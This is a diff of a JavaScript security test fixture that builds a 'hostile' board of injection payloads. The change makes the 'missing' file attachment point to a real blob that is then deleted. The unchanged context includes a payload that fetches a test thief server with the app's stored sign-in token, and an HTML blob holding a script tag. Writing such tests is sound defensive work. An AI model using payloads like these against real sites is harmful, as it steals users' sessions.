@@ -125,6 +125,7 @@ async function hostileBoard() {
   const steal = `fetch('${thief.address}/'+localStorage.getItem('keelboard.sign-in'),{mode:'no-cors'})`;
   const picture = await board("blob", { type: "image/png", bytes: [...Buffer.from(PNG, "base64")] });
   const download = await board("blob", { type: "text/html", bytes: [...Buffer.from("<script>pwn('file')</script>")] });
+  const missing = await board("blob", { type: "image/gif", bytes: [0] });
   const wide = "w".repeat(400);
   await push("hostile", {
     title: payload("title"),
@@ -136,10 +137,11 @@ async function hostileBoard() {
     files: [
       { name: payload("picture"), url: picture },
       { name: payload("download"), url: download },
-      { name: payload("missing"), url: `/_blob/${"0".repeat(32)}` },
+      { name: payload("missing"), url: missing },
     ],
     project: { hidden: true },
   });
+  await board("lose", { url: missing });
   // The card then names the option in its heading too.
   await sendAnswer("hostile", { choice: "a" });
   return board("signed-in");
